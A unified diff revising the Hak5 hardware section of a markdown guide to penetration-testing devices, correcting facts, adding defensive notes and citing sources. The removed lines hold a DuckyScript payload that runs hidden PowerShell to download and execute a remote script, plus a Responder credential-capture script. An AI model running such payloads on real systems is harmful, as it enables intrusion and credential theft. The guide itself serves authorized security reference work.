@@ -19,7 +19,7 @@ Intermediate
 </td></tr>
 <tr><th scope="row" align="left" valign="top">Reading time</th><td>
 
-About 29 min (6,572 words at 230 words a minute)
+About 33 min (7,665 words at 230 words a minute)
 
 </td></tr>
 <tr><th scope="row" align="left" valign="top">Read this when</th><td>
@@ -72,232 +72,159 @@ No review recorded yet
 
 ## 1. Hak5 Ecosystem
 
-Hak5 produces a professional-grade line of penetration testing hardware used by security researchers, red team operators, and authorized network assessors. All devices are designed and sold for authorized security testing only.
+Hak5 produces a line of penetration-testing hardware intended for authorized security testing only. Sources are listed per device at the end of this section, documentation and repositories alike, with the shop product page added where a fact comes only from the shop; where a detail could not be confirmed on a maker page it is marked as not confirmed, and the linked documentation is the authority. Product currency (what the shop sells today) is noted where a device has been succeeded or is no longer sold.
 
 ### 1.1 WiFi Pineapple Mark VII
 
-The WiFi Pineapple Mark VII is a dual-radio 802.11 a/b/g/n/ac platform designed for wireless security assessments. It runs a custom OpenWrt-based firmware with a web-based management interface.
+The WiFi Pineapple Mark VII is a wireless-assessment platform with three dedicated role-based radios. Its radios cover 2.4 GHz 802.11 b/g/n; 5 GHz 802.11ac is added by the MK7AC adapter, bundled as the Mark VII+AC. It runs a custom firmware (its base is not named on a maker page) with a web-based management interface reached at `http://172.16.42.1:1471`.
 
-Core Modules:
+Documented capabilities:
 
-- PineAP: The primary rogue access point engine. Broadcasts SSIDs harvested from probe requests, enabling authorized testing of client association behavior. Configurable beacon interval, TX power, and MAC address.
-- Evil Portal: Captive portal module for authorized phishing simulations. Supports custom HTML/PHP portal pages, credential logging, and automatic client redirection.
-- SSLsplit: Transparent TLS/SSL proxy for authorized MITM assessments. Intercepts encrypted sessions and logs plaintext for analysis.
-- DNSspoof: DNS spoofing module for authorized redirect testing. Maps queried hostnames to attacker-controlled IPs.
-- REST API: Full device management via JSON REST API. Enables scripted automation of campaigns, module control, and log retrieval.
-- Cloud C2 Integration: Remote management via Hak5's Cloud C2 platform. Supports device tunneling, payload deployment, and loot retrieval over internet-routed connections.
+- PineAP: the Mark VII's rogue-access-point engine. It collects SSIDs from the probe requests of nearby clients and access points and can advertise a Broadcast SSID Pool; the PineAP page documents its modes, filters, the impersonation BSSID, and Open, Evil WPA and Evil Enterprise access points. Beacon-interval and TX-power settings are not documented on that page.
+- Evil Portal and DNSspoof are modules in the official Mark VII module repository (`github.com/hak5/pineapple-modules`): Evil Portal provides captive-portal skeletons (its portal pages are PHP), and DNSspoof maps a queried hostname to a chosen address. SSLsplit is not in the official Mark VII module repository.
+- A token-authenticated REST API drives device management; the developer documentation groups it into notifications, dashboard, campaigns, PineAP, recon, modules and settings.
+- With Cloud C2, a connected server takes over most of the Pineapple's configuration and operation (recon, PineAP, filters) and can receive exfiltrated reports.
 
-WiFi Coconut: A companion device featuring 14 simultaneous 2.4 GHz radios, enabling full-band 802.11 capture across all channels simultaneously. Used with Kismet for comprehensive wireless spectrum monitoring during authorized assessments.
+Reports are saved locally under `/root/loot/` and can also be sent to a connected Cloud C2 server; Hak5's documented Campaign modes drive a recon-and-capture run rather than a hand-built sequence. The attack class here is the rogue or evil-twin access point; defenders counter it, as a matter of general practice rather than from a maker page, with wireless intrusion detection, WPA2/WPA3-Enterprise with server-certificate validation, and by not auto-joining open networks.
 
-Operational workflow:
-```
-1. Connect to Pineapple management AP (172.16.42.1)
-2. Configure PineAP: enable beacon flood, set SSID pool
-3. Activate Evil Portal with custom landing page
-4. Monitor associations in real-time via dashboard
-5. Retrieve loot via Cloud C2 or local web UI
-```
+WiFi Coconut: a companion USB device with 14 integrated 2.4 GHz radios that passively sniff the whole 2.4 GHz band at once and can feed Kismet. The WiFi Coconut is not currently sold: its shop page, in the most recent capture (December 2025), showed production temporarily suspended; its documentation remains online.
 
 ### 1.2 USB Rubber Ducky
 
-The USB Rubber Ducky is a keystroke injection tool that presents as a USB HID keyboard, executing scripted payloads at machine speed the moment it is plugged in.
+The USB Rubber Ducky is a keystroke injection tool that presents as a USB HID keyboard, executing scripted payloads at machine speed the moment it is plugged in. The current (2022) hardware runs DuckyScript 3.0, which adds control flow (`if`/`then`/`else`), `WHILE` loops, functions and extensions to the original keystroke commands.
 
-DuckyScript Language:
+Common DuckyScript commands (per the quick reference):
 
 | Command | Description | Example |
 |---------|-------------|---------|
 | `DELAY` | Wait in milliseconds | `DELAY 1000` |
 | `STRING` | Type literal text | `STRING Hello World` |
-| `ENTER` | Press Enter key | `ENTER` |
+| `ENTER` | Press Enter | `ENTER` |
 | `GUI` | Windows/Super key combo | `GUI r` |
 | `ALT` | Alt key combo | `ALT F4` |
 | `CTRL` | Control key combo | `CTRL c` |
 | `SHIFT` | Shift key combo | `SHIFT F10` |
 | `REM` | Comment line | `REM This is a comment` |
-| `REPEAT` | Repeat previous line | `REPEAT 5` |
-| `DEFAULT_DELAY` | Set global delay | `DEFAULT_DELAY 100` |
 
-Example payload (open Run dialog and execute command):
+DuckyScript 3.0 repeats with `WHILE ... END_WHILE`; the original `REPEAT` and `DEFAULT_DELAY` keywords are not in the current documentation.
+
+A harmless example using documented DuckyScript commands (open the Run dialog and launch Notepad):
 ```ducky
 DELAY 1000
 GUI r
 DELAY 500
-STRING powershell -NoP -NonI -W Hidden -Exec Bypass
-ENTER
-DELAY 800
-STRING Invoke-WebRequest -Uri http://192.168.1.10/stage.ps1 -OutFile $env:TEMP\s.ps1; & $env:TEMP\s.ps1
+STRING notepad
 ENTER
 ```
+Keystroke injection works because a host trusts an attached keyboard; that trust is what makes a malicious cable or flash drive dangerous. Defenders limit it, as general practice rather than from a maker page, with device-control policies (USB allow-lists, blocking new HID devices), screen locks, and least-privilege accounts. Payloads for authorized testing live in the community repository `github.com/hak5/usbrubberducky-payloads`, organized by attack category.
 
-Twin Duck Firmware: Modified firmware enabling simultaneous HID and mass storage modes. The device appears as both a keyboard and a USB flash drive, allowing payload delivery combined with file exfiltration.
-
-Payload Studio: Browser-based IDE at payloadstudio.hak5.org for authoring, testing, and encoding DuckyScript payloads. Features syntax highlighting, error checking, and direct device flashing.
-
-Community Payloads: `github.com/hak5/usbrubberducky-payloads`, curated repository of community-contributed payloads organized by OS and attack category.
+The current Ducky acts as a keyboard and a flash drive together with `ATTACKMODE HID STORAGE`; flashing legacy or third-party firmware onto the current hardware renders it irrecoverable. Payload Studio (`payloadstudio.hak5.org`) is a browser IDE with syntax highlighting, auto-completion and live error-checking; it compiles a payload to an `inject.bin` that is copied onto the Ducky's storage in arming mode (it does not flash the device).
 
 ### 1.3 Bash Bunny
 
-The Bash Bunny is a multi-function USB attack platform running a full Debian Linux environment, capable of appearing as various USB device types simultaneously.
+The Bash Bunny is a multi-function USB attack platform that runs a full Debian Linux environment and can present as several USB device types. The current model is the Bash Bunny Mark II.
 
-ATTACKMODE Configuration:
-
-```bash
-# Appear as HID keyboard + mass storage
-ATTACKMODE HID STORAGE
-
-# Appear as Ethernet adapter (Linux RNDIS) + HID
-ATTACKMODE RNDIS_ETHERNET HID
-
-# Appear as Ethernet adapter (ECM, macOS/Linux) + storage
-ATTACKMODE ECM_ETHERNET STORAGE
-
-# Pure HID mode
-ATTACKMODE HID
+`ATTACKMODE` sets the USB personas; the documented combinations include:
 ```
-
-Bunny Script structure:
-```bash
-#!/bin/bash
-# payloads/switch1/payload.sh
-ATTACKMODE RNDIS_ETHERNET HID
-
-# Wait for network
-while ! ip route | grep -q default; do sleep 1; done
-
-# Run responder for credential capture (authorized testing)
-cd /tools/responder
-python Responder.py -I usb0 -wrf
-
-# Exfiltrate loot
-cp /tmp/Responder-Session.log /root/udisk/loot/
+ATTACKMODE HID STORAGE          # keyboard + flash drive
+ATTACKMODE HID RNDIS_ETHERNET   # keyboard + Windows (and some Linux) Ethernet
+ATTACKMODE STORAGE ECM_ETHERNET # flash drive + Linux/macOS/Android Ethernet
+ATTACKMODE HID                  # keyboard only
 ```
+RNDIS is the Windows Ethernet mode (and some Linux); ECM is the Linux, macOS and Android mode.
 
-Pre-installed tools: `responder`, `nmap`, `impacket`, `metasploit` (framework), `tcpdump`, `python3`, `curl`, `wget`
+A payload is a `payload.txt` file in a switch folder (for example `payloads/switch1/payload.txt`). Rather than reproduce a credential-capture script, note the class: the official QuickCreds payload (`github.com/hak5/bashbunny-payloads`) runs Responder over the Bunny's USB-Ethernet persona to collect network authentication material from a locked host, a class defenders counter, as general practice rather than from a maker page, by disabling LLMNR and NBT-NS, limiting NTLM, and locking the USB HID and Ethernet attack surface. Responder and impacket are not pre-installed; they are added under `/tools` (the shop markets common tools as "at the ready"). On the Mark II, `udisk mount` is run before loot is written to `/root/udisk`.
 
-LED Status Codes:
+LED status (per the documentation):
 
-| Color/Pattern | Meaning |
+| Color and pattern | Meaning |
 |--------------|---------|
-| Solid Red | Booting |
-| Flashing Red | Arming mode |
-| Solid Amber | Standby |
-| Flashing Green | Attack running |
-| Solid Blue | Finished |
-| Flashing Magenta | Error |
+| Green, blinking | Booting |
+| Blue, blinking | Arming mode |
+| Magenta, solid | Payload SETUP |
+| Yellow, single blink | Payload ATTACK |
+| Green | Payload FINISH |
+| Red, slow blink | Payload FAIL |
+| Red and blue, alternating | Recovery mode or firmware flashing (firmware 1.1 and later; red blinking on firmware 1.0) |
 
-Switch positions: Switch 1, Switch 2 (attack payloads), Switch 3 (arming mode for payload editing via mass storage).
+Switch positions 1 and 2 run attack payloads; position 3 (closest to the USB plug) boots arming mode, enabling serial and mass storage.
 
 ### 1.4 Shark Jack
 
-The Shark Jack is an inline network attack tool designed to auto-execute payloads when connected to a live network port.
+The Shark Jack is a network attack tool that runs a payload when it boots with its switch in the attack position. It runs OpenWrt on an internal MIPS processor (`MT7628DAN`). Pre-installed tools include `autossh`, `nmap`, `nc`, `wget` and `python`; loot is stored under `/root/loot/`, and it integrates with Cloud C2 (`C2CONNECT`).
 
-- Runs OpenWrt on internal MIPS processor
-- Auto-attack on plug: configured payload executes immediately upon detecting link-up
-- Loot storage: internal storage for captured credentials, scan results, and network data
-- Cloud C2 integration for remote payload delivery and loot retrieval
-- Built-in nmap for rapid network reconnaissance
-- Battery-powered for untethered deployment
-- RJ45 jack doubles as charging interface
+Two variants differ in power: the original Shark Jack has a short (about 10 to 15 minute) internal battery for untethered use, while the Shark Jack Cable has no battery and is USB-C powered. The device charges over USB-C with the switch in the OFF/charging position; the RJ45 jack is not a charging interface.
 
-Example payload:
-```bash
-#!/bin/bash
-# Network recon on plug
-nmap -sn $(ip route | grep -oP '\d+\.\d+\.\d+\.\d+/\d+' | head -1) -oX /root/loot/hosts.xml
-nmap -sV -O $(cat /root/loot/hosts.xml | grep -oP 'addr="\K[^"]+') -oN /root/loot/services.txt
-```
+A scan payload sets a network mode and waits for an address before scanning, as Hak5's Sample-Nmap-Payload does (`github.com/hak5/sharkjack-payloads`): `NETMODE DHCP_CLIENT`, wait for a lease, run `nmap`, and write results to `/root/loot/`. Host discovery like that is the mild end of the device's use; unauthorized service and OS scanning is intrusive and usually logged.
 
 ### 1.5 LAN Turtle
 
-The LAN Turtle is a covert USB Ethernet adapter that provides persistent remote access and network intelligence gathering when deployed in authorized environments.
+The LAN Turtle is a covert USB Ethernet adapter that provides persistent remote access and reconnaissance. It appears to the host as a standard USB Ethernet adapter and is powered entirely by the host USB port (5 V at about 200 mA). It is built on a MIPS Atheros AR9331 SoC with a module system (no maker page names its firmware base as OpenWrt).
 
-- USB Ethernet disguise: appears as a standard USB Ethernet adapter to the host OS
-- Runs OpenWrt with modular architecture
-- Available modules:
-  - `autossh`: persistent reverse SSH tunnel to remote server
-  - `meterpreter`: Metasploit Meterpreter reverse shell
-  - `responder`: SMB/HTTP credential harvesting (authorized)
-  - `nmap`: network scanning and discovery
-  - `Cloud C2`: Hak5 remote management integration
-  - `DNSspoof`: local DNS manipulation
-  - `Mitmf`: man-in-the-middle framework
-- Powered entirely by host USB port: no external power required
-- Web-based module management interface via SSH tunnel
+Modules are managed from the text-based Turtle Shell over SSH, not a web interface. The official module list (`github.com/hak5/lanturtle-modules`) includes `autossh`, `meterpreter` and `meterpreter-https`, `responder`, `nmap-scan` and `dns-spoof`. Cloud C2 is a built-in capability of the device ("Cloud C2 Ready"), not a module, and there is no Mitmf module in the official list.
+
+Currency: the shop has succeeded the original LAN Turtle (now shown Sold Out) with the LAN Turtle Hub; the documentation site keeps a manual for each.
 
 ### 1.6 Packet Squirrel
 
-The Packet Squirrel is a transparent Layer 2 network tap and MITM device designed for authorized inline network monitoring.
+The Packet Squirrel is a device-in-the-middle Ethernet multi-tool. The current model is the Packet Squirrel Mark II (firmware 4.0.0 or newer); the original is the earlier model. It is Linux-based.
 
-- Layer 2 transparent tap: passes traffic without disrupting network communication
-- Inline deployment: sits between two network devices, invisible to both
-- Runs OpenWrt with configurable payloads
-- 4-position payload switch for field-selectable attack modes
-- Built-in tools: `tcpdump`, `nmap`, `openvpn`, `dnsspoof`
-- VPN mode: routes captured traffic through encrypted tunnel for remote analysis
-- DNS spoofing mode: modifies DNS responses in-flight for authorized redirect testing
-- Loot written to USB mass storage
-- Passive monitoring mode for no-modification traffic capture
+In TRANSPARENT mode it operates as a transparent layer-2 bridge and is not visible on the network; in BRIDGE and NAT modes it still appears as a network device. A four-position switch selects the mode: positions 1 to 3 run payloads, and position 4 is Arming and Configuration. `tcpdump` is pre-installed; the Mark II adds WireGuard and OpenVPN in every network mode where the device has an IP address (NAT, BRIDGE and JAIL, but not TRANSPARENT or ISOLATE) and a `SPOOFDNS` command for DNS spoofing. The standalone VPN mode of the original was removed in the Mark II because VPN is now available in every mode where the device has an address.
 
-Capture example:
-```bash
-tcpdump -i eth0 -w /root/udisk/capture-$(date +%Y%m%d-%H%M%S).pcap
+Captures are written to external USB storage, for example:
+```
+tcpdump -i br-lan -w /usb/capture-$(date +%Y%m%d-%H%M%S).pcap
 ```
 
 ### 1.7 Key Croc
 
-The Key Croc is a USB keyboard pass-through implant that captures keystrokes and can inject HID payloads triggered by specific keywords.
+The Key Croc is a keylogging USB implant. The connected keyboard passes through to the target while every keystroke is saved to a log on the device. When the target types a defined string, the matching payload runs, so it can inject DuckyScript keystrokes on a keyword trigger. It has an onboard 2.4 GHz WiFi module, integrates with Cloud C2, and runs a Debian base (Python support is not confirmed on a maker page).
 
-- USB keyboard pass-through: the connected keyboard continues to function normally
-- Loot logger: captures all keystrokes to local storage
-- Keyword-triggered HID injection: monitors keystroke stream for defined trigger words, then injects DuckyScript payload
-- Built-in WiFi for remote C2 communication
-- Cloud C2 integration for remote management
-- Runs Debian Linux with Python support
-
-Keyword trigger example:
+The trigger is written with `MATCH`, followed by the payload's commands:
 ```
-WHEN [any] CONTAINS "cmd" EXECUTE payload.txt
+MATCH cmd
+QUACK STRING echo triggered
 ```
+A keystroke-matched payload like that is how the implant reacts to a specific typed string; the payload itself is ordinary DuckyScript.
 
 ### 1.8 O.MG Cable
 
-The O.MG Cable is a USB cable with an embedded WiFi-enabled microcontroller, visually indistinguishable from standard charging cables.
+The O.MG Cable is made by Mischief Gadgets (the O.MG team, `o.mg.lol`); Hak5 retails it, hosts its payload repository, and is listed as the manufacturer (Hak5 LLC) on the shop's EU compliance block. It is a USB cable with an embedded WiFi-enabled microcontroller, visually similar to standard charging cables.
 
-Available variants:
-- Lightning to USB-A
-- USB-A to USB-A
-- USB-C to USB-C and cross-variants
+Variants pair a USB-A or USB-C active end with a Lightning, Micro-USB or USB-C passthrough; there is no USB-A-to-USB-A variant. The cable creates its own WiFi access point and is controlled from a web panel at `http://192.168.4.1`. It injects keystrokes with DuckyScript 2 on the Basic tier and DuckyScript 3 on the Elite tier.
 
-Capabilities:
-- WiFi AP: device creates its own WiFi access point for remote operator control
-- DuckyScript execution: full keystroke injection capability
-- Geofencing: payloads activate or deactivate based on GPS/WiFi location triggers
-- Self-destruct: remote wipe of all payload data to prevent forensic recovery
-- Keystroke exfiltration: logs keystrokes over WiFi in real-time
-- Web-based control panel accessible via connected WiFi
+On both tiers, geofencing runs or holds a payload on the presence or absence of a 2.4 GHz WiFi SSID or BSSID (there is no GPS), and a self-destruct erases payloads and loot, optionally also disconnecting the cable's data lines, after which recovery needs a firmware reflash. The Elite tier adds a passive hardware keylogger for Full Speed USB keyboards that stores up to 650,000 keystrokes, read from the web UI's keylogger tab.
 
 ### 1.9 Screen Crab
 
-The Screen Crab is an inline HDMI capture device for authorized video signal monitoring.
-
-- Passes HDMI signal transparently between source and display
-- Captures screen content to microSD card at configurable frame rates
-- WiFi exfiltration: streams or uploads captures to remote server
-- Powered by HDMI's 5V supply line or USB-C auxiliary
-- Used in authorized physical security assessments for screen content capture
+The Screen Crab is an inline HDMI capture implant intended for authorized video-signal monitoring. It passes the HDMI signal through an onboard splitter with no interruption or lag on the output display. It captures either screenshots at a configurable interval in seconds (`CAPTURE_INTERVAL`) or MPEG4 video at 2, 4 or 16 Mbps (`VIDEO_BITRATE LOW/MEDIUM/HIGH`) to a microSD card, and can stream screenshots to a Cloud C2 server over WiFi. It is powered over USB-C (5 V, 1 A).
 
 ### 1.10 Cloud C2
 
-Hak5's Cloud C2 is a self-hosted remote management platform for centrally managing all Hak5 devices in authorized deployments.
+Hak5's Cloud C2 is a self-hosted, web-based command-and-control suite for networked Hak5 gear. It works with the WiFi Pineapple, LAN Turtle, Packet Squirrel, Screen Crab, Shark Jack and Key Croc. Devices tunnel outbound through NAT and firewalls so an operator reaches them remotely, and loot is collected centrally. Remote control is per device: the Key Croc, for example, documents remote keystroke monitoring, injection, exfiltration and payload management; a general push-and-run feature across every device is not documented.
 
-- Unified dashboard for WiFi Pineapple, Bash Bunny, LAN Turtle, Shark Jack, Key Croc, Packet Squirrel
-- Device tunneling: establishes outbound connections through NAT/firewall for remote access
-- Payload delivery: push and execute payloads on deployed devices
-- Loot retrieval: centralized collection of captured data from all devices
-- Self-hosted on VPS or local server: `./c2-3.0.0_amd64_linux -hostname yourdomain.com -https`
-- REST API for automation and SIEM integration
+It is self-hosted on a VPS or local server: the server binary (currently `c2-3.2.0`) is run with a required `-hostname` and an optional `-https` flag, and HTTPS needs a DNS name and ports 80 and 443.
+
+### Sources for the Hak5 section
+
+Hak5 product documentation and official repositories, read 2026-11-30. The documentation and repositories each device's facts are drawn from are listed per device below; facts about current products, radios and tiers come from the device's Hak5 shop product page, read 2026-11-30 from the live shop and, where the live page returned a bot challenge, the most recent Internet Archive capture. Not every device is a current shop product: the original LAN Turtle has been succeeded in the shop by the LAN Turtle Hub, and the WiFi Coconut is not currently sold (production temporarily suspended as of the most recent capture of its shop page, December 2025); the documentation site still hosts a manual for each. The O.MG Cable is made by Mischief Gadgets (o.mg.lol) and retailed by Hak5.
+
+- WiFi Pineapple Mark VII: docs <https://documentation.hak5.org/wifi-pineapple/>; modules <https://github.com/hak5/pineapple-modules>; developer docs <https://github.com/hak5/mk7-docs>; shop (radios, MK7AC) <https://web.archive.org/web/20261115230653/https://shop.hak5.org/products/wifi-pineapple>
+- WiFi Coconut: docs <https://documentation.hak5.org/wifi-coconut/>; software <https://github.com/hak5/hak5-wifi-coconut>; shop (production suspended) <https://web.archive.org/web/20251224032914/https://shop.hak5.org/products/wifi-coconut>
+- USB Rubber Ducky (DuckyScript 3.0): docs <https://documentation.hak5.org/hak5-usb-rubber-ducky/>; payloads <https://github.com/hak5/usbrubberducky-payloads>; Payload Studio <https://payloadstudio.hak5.org>
+- Bash Bunny (Mark II): docs <https://documentation.hak5.org/bash-bunny/>; payloads <https://github.com/hak5/bashbunny-payloads>; shop (Mark II) <https://web.archive.org/web/20261027134620/https://shop.hak5.org/products/bash-bunny>
+- Shark Jack: docs <https://documentation.hak5.org/shark-jack/>; payloads <https://github.com/hak5/sharkjack-payloads>
+- LAN Turtle: docs <https://documentation.hak5.org/lan-turtle/>; modules <https://github.com/hak5/lanturtle-modules>; shop (succeeded by the LAN Turtle Hub) <https://web.archive.org/web/20261022071714/https://shop.hak5.org/products/lan-turtle>
+- Packet Squirrel (Mark II): docs <https://documentation.hak5.org/packet-squirrel-mark-ii/>; payloads <https://github.com/hak5/packetsquirrel-payloads>; shop (Linux base) <https://shop.hak5.org/products/packet-squirrel-mark-ii>
+- Key Croc: docs <https://documentation.hak5.org/key-croc/>; payloads <https://github.com/hak5/keycroc-payloads>
+- O.MG Cable (made by Mischief Gadgets): <https://o.mg.lol/>; firmware behavior <https://github.com/O-MG/O.MG-Firmware>; payloads hosted by Hak5 <https://github.com/hak5/omg-payloads>; shop (tiers, variants, keylogger) <https://web.archive.org/web/20261107134019/https://shop.hak5.org/products/omg-cable>
+- Screen Crab: docs <https://documentation.hak5.org/screen-crab/>; shop (capture, power) <https://web.archive.org/web/20261108214521/https://shop.hak5.org/products/screen-crab>
+- Cloud C2: docs <https://documentation.hak5.org/cloud-c2/>; shop (device list) <https://web.archive.org/web/20261126062403/https://shop.hak5.org/products/c2>
+
+Not confirmed on a maker page in this review (the linked documentation is the authority): the firmware base of the WiFi Pineapple and LAN Turtle, and whether the Packet Squirrel's documented Linux base is OpenWrt; Key Croc Python support; and Evil Portal credential logging.
 
 ---
+
 ## 2. Great Scott Gadgets
 
 Great Scott Gadgets develops open-source hardware for RF and hardware security research. All designs are fully open-source (hardware and firmware), enabling independent verification and modification.
